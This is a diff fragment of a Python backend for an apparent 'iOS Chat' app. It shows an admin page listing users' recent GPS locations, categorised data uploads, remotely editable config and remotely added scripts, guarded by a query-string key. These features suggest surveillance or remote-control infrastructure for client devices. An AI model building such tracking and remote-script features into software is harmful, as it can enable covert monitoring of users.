+    msgs = db_all("SELECT COUNT(*) c FROM messages")[0]["c"]
+    files = db_all("SELECT COUNT(*) c, COALESCE(SUM(size),0) s FROM files")[0]
+    loc_total = db_all("SELECT COUNT(*) c FROM locations")[0]["c"]
+    locs = db_all("SELECT l.id, l.kind, l.lat, l.lon, l.accuracy, l.speed, l.point_ts, l.created_at, us.username FROM locations l JOIN users us ON us.id=l.user_id ORDER BY l.id DESC LIMIT 50")
+    def esc(s):
+        return (str(s) if s is not None else "").replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;")
+    rows_u = "".join("<tr><td>%s</td><td>%s</td><td>%s</td><td>%s</td></tr>" % (esc(u["id"]), esc(u["username"]), esc(u["display_name"]), esc(u["role"])) for u in users)
+    rows_c = "".join("<tr><td>%s</td><td>%s</td><td>%s</td></tr>" % (esc(c["kind"]), esc(c["c"]), esc(c["sz"])) for c in counts)
+    rows_up = "".join("<tr><td>%s</td><td>%s</td><td>%s</td><td>%s</td><td>%s</td></tr>" % (esc(u["id"]), esc(u["username"]), esc(u["kind"]), esc(u["size"]), esc(time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(u["created_at"] / 1000)))) for u in uploads)
+    rows_loc = "".join("<tr><td>%s</td><td>%s</td><td>%s</td><td>%.6f</td><td>%.6f</td><td>%s</td><td>%s</td><td>%s</td></tr>" % (
+        esc(l["id"]), esc(l["username"]), esc(l["kind"]), float(l["lat"] or 0), float(l["lon"] or 0),
+        esc("%.1f" % float(l["accuracy"] or 0)), esc("%.2f" % float(l["speed"] or 0)),
+        esc(time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(float(l["point_ts"] or 0)))),
+    ) for l in locs)
+    cfg_json = esc(json.dumps(load_config(), ensure_ascii=False, indent=2))
+    scripts = db_all("SELECT name, version, updated_at FROM scripts ORDER BY name")
+    rows_s = "".join("<tr><td>%s</td><td>%s</td><td>%s</td></tr>" % (
+        esc(s["name"]), esc(s["version"]),
+        esc(time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(s["updated_at"] / 1000))),
+    ) for s in scripts)
+    return """<!doctype html><html><head><meta charset="utf-8"><title>iOS Chat Admin</title>
+<style>body{font-family:system-ui;margin:24px;background:#0f1115;color:#e6e6e6}h1,h2{color:#9ad1ff}table{border-collapse:collapse;width:100%%;margin-bottom:24px}td,th{border:1px solid #2a2f3a;padding:6px 10px;text-align:left;font-size:14px}th{background:#1a1f2b}.k{color:#7ee787;font-size:18px;margin-right:24px}meta{}</style></head><body>
+<h1>iOS Chat &amp; Data Backend</h1>
+<div><span class="k">用户: %d</span><span class="k">消息: %d</span><span class="k">文件: %d (%d bytes)</span><span class="k">上传条目: %d</span><span class="k">定位点: %d</span></div>
+<h2>实时定位（最近 50 个点）</h2><table><tr><th>id</th><th>user</th><th>kind</th><th>lat</th><th>lon</th><th>accuracy(m)</th><th>speed(m/s)</th><th>定位时间</th></tr>%s</table>
+<h2>远程配置（POST /api/config 可改）</h2><pre style="background:#1a1f2b;padding:12px;border:1px solid #2a2f3a;font-size:13px">%s</pre>
+<h2>远程脚本（POST /api/scripts 可加）</h2><table><tr><th>name</th><th>version</th><th>updated</th></tr>%s</table>
+<h2>上传数据分类</h2><table><tr><th>kind</th><th>条数</th><th>总字节</th></tr>%s</table>
+<h2>用户</h2><table><tr><th>id</th><th>username</th><th>display</th><th>role</th></tr>%s</table>
+<h2>最近 200 条上传</h2><table><tr><th>id</th><th>user</th><th>kind</th><th>size</th><th>time</th></tr>%s</table>
+</body></html>""" % (len(users), msgs, files["c"], files["s"] or 0, len(uploads), loc_total, rows_loc, cfg_json, rows_s, rows_c, rows_u, rows_up)
+
+
+async def handle_conn(reader, writer):
+    try:
+        while True:
+            req = await read_http_request(reader, writer)
+            if req is None:
+                break
+            method, path, q, headers, body, upgrade = req
+            if upgrade and path == "/ws":
+                user = route_ws(reader, writer, q, headers, path)
+                if not user:
+                    writer.close()
+                    return
+                await ws_loop(reader, writer, user)
+                writer.close()
+                return
+            resp = None
+            if path == "/admin" or path == "/admin/":
+                if q.get("key") == ADMIN_KEY:
+                    resp = http_response(200, admin_html(), "text/html; charset=utf-8")
+                else:
+                    resp = http_response(401, "admin key required", "text/plain; charset=utf-8")
+            elif path.startswith("/files/"):
+                resp = await serve_file(path, q, headers, writer)
+            elif path.startswith("/api/"):
+                peer = writer.get_extra_info("peername")
+                client_ip = peer[0] if peer else ""
+                resp = await handle_api(method, path, q, headers, body, writer, client_ip)
+            elif path == "/":
+                resp = http_response(200, "iOS Chat backend running. Try /api/health", "text/plain; charset=utf-8")
+            if resp is None:
+                resp = http_response(404, b'{"error":"not found"}')
+            writer.write(resp)
+            await writer.drain()
+            writer.close()
+            return
+    except Exception:
+        traceback.print_exc()
+        try:
+            writer.close()
+        except Exception:
+            pass
+
+
+async def main():
+    server = await asyncio.start_server(handle_conn, "0.0.0.0", PORT, reuse_address=True)
+    print("ioschat listening on %d, db=%s" % (PORT, DB_PATH), flush=True)
+    async with server:
+        await server.serve_forever()
+
+
+if __name__ == "__main__":
+    asyncio.run(main())
